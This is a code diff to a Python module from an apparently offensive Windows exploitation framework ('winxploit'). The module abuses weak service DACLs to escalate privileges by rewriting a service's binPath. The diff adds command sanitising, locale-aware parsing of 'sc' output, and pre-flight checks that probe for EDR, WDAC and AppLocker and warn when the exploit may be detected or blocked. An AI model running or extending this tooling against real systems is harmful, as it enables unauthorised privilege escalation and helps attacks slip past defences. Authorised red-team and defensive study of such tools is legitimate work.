@@ -17,6 +17,7 @@ MITRE ATT&CK: T1543.003 (Create or Modify System Process: Windows Service)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -35,6 +36,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+from winxploit.utils.locale import parse_sc_query, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 
 class ServiceDACLAbuse(BaseModule):
@@ -170,8 +179,16 @@ class ServiceDACLAbuse(BaseModule):
         try:
             current_sid = await self._get_current_user_sid(session)
             service_name = self.get_option("SERVICE_NAME")
-            command = self.get_option("COMMAND")
+            raw_command = self.get_option("COMMAND")
             auto_select = self.get_option("AUTO_SELECT")
+
+            # Sanitize command to prevent injection
+            try:
+                command = sanitize_command_arg(raw_command)
+            except ValueError as ve:
+                return ModuleResult.failure(
+                    error=f"COMMAND option contains unsafe content: {ve}"
+                )
 
             # -- Resolve target service -----------------------------------------
             if not service_name and auto_select:
@@ -324,6 +341,46 @@ class ServiceDACLAbuse(BaseModule):
         except Exception:
             return False
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} — "
+                    "service reconfiguration and process spawning may "
+                    "trigger alerts"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            wdac_enforced = await check_wdac_status(session)
+            if wdac_enforced:
+                warnings.append(
+                    "WDAC is enforcing — commands executed via modified "
+                    "binPath may be blocked if they launch unsigned binaries"
+                )
+        except Exception as exc:
+            logger.debug("WDAC pre-flight check failed: %s", exc)
+
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                exe_rules = applocker_rules.get("Exe", 0)
+                warnings.append(
+                    f"AppLocker is enforcing ({exe_rules} Exe rules) — "
+                    "service binPath commands may be blocked by policy"
+                )
+        except Exception as exc:
+            logger.debug("AppLocker pre-flight check failed: %s", exc)
+
+        return warnings
+
     # ======================================================================
     # Helpers
     # ======================================================================
@@ -349,23 +406,39 @@ class ServiceDACLAbuse(BaseModule):
         return ""
 
     async def _get_service_binpath(self, session: Any, service_name: str) -> str:
-        """Query the current binary path of a service via ``sc qc``."""
+        """Query the current binary path of a service via ``sc qc``.
+
+        Uses locale-aware matching for the BINARY_PATH_NAME field, which
+        varies across Windows display languages.
+        """
         stdout, _, rc = await self._exec(session, f'sc qc "{service_name}"')
         if rc != 0 or not stdout:
             return ""
 
+        # Locale-aware binary path field keywords (uppercase for comparison).
+        _BINPATH_KEYWORDS = (
+            "BINARY_PATH_NAME",   # English
+            "BINÄR_PFADNAME",     # German
+            "NOM_CHEMIN_BINAIRE", # French
+            "NOMBRE_RUTA_BINARIO",# Spanish
+            "BINARY",             # Fallback partial match
+        )
+
         for line in stdout.splitlines():
-            line = line.strip()
-            if line.upper().startswith("BINARY_PATH_NAME"):
-                parts = line.split(":", 1)
-                if len(parts) == 2:
-                    return parts[1].strip()
+            stripped = line.strip()
+            if not stripped or ":" not in stripped:
+                continue
+            field_name = stripped.split(":", 1)[0].strip().upper()
+            if any(kw in field_name for kw in _BINPATH_KEYWORDS):
+                return stripped.split(":", 1)[1].strip()
         return ""
 
     async def _find_vulnerable_services(
         self, session: Any, current_sid: str
     ) -> list[dict[str, Any]]:
         """Enumerate all services and return those with weak DACLs.
+
+        Uses :func:`parse_sc_query` for locale-aware service name extraction.
 
         Returns a list of dicts with ``service_name`` and ``access`` keys.
         """
@@ -378,13 +451,8 @@ class ServiceDACLAbuse(BaseModule):
         if rc != 0 or not stdout:
             return vulnerable
 
-        service_names: list[str] = []
-        for line in stdout.splitlines():
-            line = line.strip()
-            if line.startswith("SERVICE_NAME:"):
-                name = line.split(":", 1)[1].strip()
-                if name:
-                    service_names.append(name)
+        services = parse_sc_query(stdout)
+        service_names = [svc.name for svc in services if svc.name]
 
         for svc_name in service_names:
             access = await self._check_single_service(
